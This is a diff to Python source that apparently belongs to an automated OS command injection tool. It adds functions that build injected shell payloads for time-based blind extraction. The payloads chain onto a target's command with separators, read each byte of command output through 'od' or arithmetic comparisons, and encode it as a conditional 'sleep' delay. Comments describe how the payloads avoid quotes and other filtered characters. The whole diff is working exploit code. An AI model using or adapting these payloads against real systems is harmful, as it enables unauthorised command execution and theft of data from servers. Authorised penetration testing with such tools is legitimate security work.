@@ -82,6 +82,18 @@ def _ordinal_expr(word, num_of_chars):
           settings.PIPE_SEPARATOR + "od -A n -t u1)")
 
 """
+The same ordinal with no quote, no '%' and no '+' in it: 'od' skips to the byte and reads that one alone.
+"""
+def _ordinal_od_expr(cmd, num_of_chars):
+  """
+  >>> any(_ in _ordinal_od_expr("id", 3) for _ in "'\\"%+")
+  False
+  """
+  cmd = "(" + cmd + ")" if checks.has_several_parts(cmd) else cmd
+  return (checks.substitution_opening(cmd) + cmd + settings.PIPE_SEPARATOR + "od -A n -v -t u1 -j " +
+          str(num_of_chars - 1) + " -N 1" + settings.CMD_SUB_SUFFIX)
+
+"""
 The interpreter reads the output as an argument of its own rather than off a pipe. It is still data
 either way - never text spliced into the program's own source, so a quote in it closes nothing -
 and a pipe would be an operator the payload is not proving. The program's own statements are parted
@@ -190,6 +202,20 @@ def _arithmetic_condition(condition):
     expression = expression.replace(test_form, arithmetic)
   return expression if re.match(r"\A[\d\s<>=!]+\Z", expression) else None
 
+# Whether a number is at most what is read off the target, as a term of an arithmetic expansion.
+def _at_most(number, term):
+  """
+  >>> _at_most(4, "$X1")
+  '4<=$X1'
+  >>> state, settings.COMPARED_BY_DIVISION = settings.COMPARED_BY_DIVISION, True
+  >>> _at_most(4, "$X1"), _at_most(0, "$X1")
+  ('($X1)/4!=0', '1')
+  >>> settings.COMPARED_BY_DIVISION = state
+  """
+  if not settings.COMPARED_BY_DIVISION:
+    return str(number) + "<=" + term
+  return "(" + term + ")/" + str(number) + "!=0" if int(number) > 0 else "1"
+
 """
 The whole measurement as one command: the delay is scaled by the comparison itself, so there is
 nothing to chain and no operator beyond the separator under test ever reaches the payload. This is
@@ -197,6 +223,8 @@ what the ';' and newline branches already say with a variable between two comman
 without one, for the separators that cannot carry a variable from one command to the next.
 """
 def _timed_comparison(timesec, expected, length_expr, comparison="=="):
+  if comparison == "<=":
+    return "sleep $((" + str(timesec) + "*(" + _at_most(expected, length_expr) + ")))"
   return ("sleep $((" + str(timesec) + "*(" + str(expected) + comparison + length_expr + ")))")
 
 # The same, delayed by the alternative interpreter rather than by 'sleep'.
@@ -491,7 +519,7 @@ def get_length(separator, cmd, candidate_length, timesec, http_request_method):
                  settings.BYTE_LOCALE_EXPORTED + separator +
                  settings.RANDOM_VAR_GENERATOR + "=" + word + separator +
                  settings.RANDOM_VAR_GENERATOR + "1=${#" + settings.RANDOM_VAR_GENERATOR + "}" + separator +
-                 "sleep $((" + str(timesec) + "*(" + str(candidate_length) + "<=$" + settings.RANDOM_VAR_GENERATOR + "1)))"
+                 "sleep $((" + str(timesec) + "*(" + _at_most(candidate_length, "$" + settings.RANDOM_VAR_GENERATOR + "1") + ")))"
                 )
 
     elif separator in ("&", "&&") and checks.substitution_nests():
@@ -592,7 +620,9 @@ def _bracketed_as(ascii_char, ordinal_expr, operator):
 def _read_as(ascii_char, arith_operator, ordinal_term, operator):
   collated = (checks.byte_collation("${" + settings.RANDOM_VAR_GENERATOR + "}", ascii_char, operator)
               if checks.ordinal_unavailable() else None)
-  return (collated + "==1") if collated else (str(ascii_char) + arith_operator + ordinal_term)
+  if collated:
+    return collated + "==1"
+  return _at_most(ascii_char, ordinal_term) if arith_operator == "<=" else str(ascii_char) + arith_operator + ordinal_term
 
 def get_char(separator, cmd, num_of_chars, ascii_char, timesec, http_request_method, operator="-le"):
   payload = ""
@@ -624,7 +654,15 @@ def get_char(separator, cmd, num_of_chars, ascii_char, timesec, http_request_met
     var_ordinal_term = checks.byte_ordinal_term("${" + settings.RANDOM_VAR_GENERATOR + "}")
     ordinal_expr = _ordinal_expr(word, num_of_chars)
 
-    if separator in (";", "\n", "\r\n") :
+    if settings.ORDINAL_THROUGH_OD:
+      ordinal = _ordinal_od_expr(cmd, num_of_chars)
+      if separator in ("|", "||"):
+        payload = ("|" + "[ " + str(ascii_char) + settings.SINGLE_WHITESPACE + inverted_operator + settings.SINGLE_WHITESPACE +
+                   ordinal + " ]" + "||" + "sleep " + str(timesec))
+      else:
+        payload = separator + _timed_comparison(timesec, ascii_char, ordinal, arith_operator)
+
+    elif separator in (";", "\n", "\r\n") :
       payload = (separator +
                 # Sliced in bytes, as the length beside it counts - exported, since a rewrite can move the counting into a command of its own.
                 settings.BYTE_LOCALE_EXPORTED + separator +
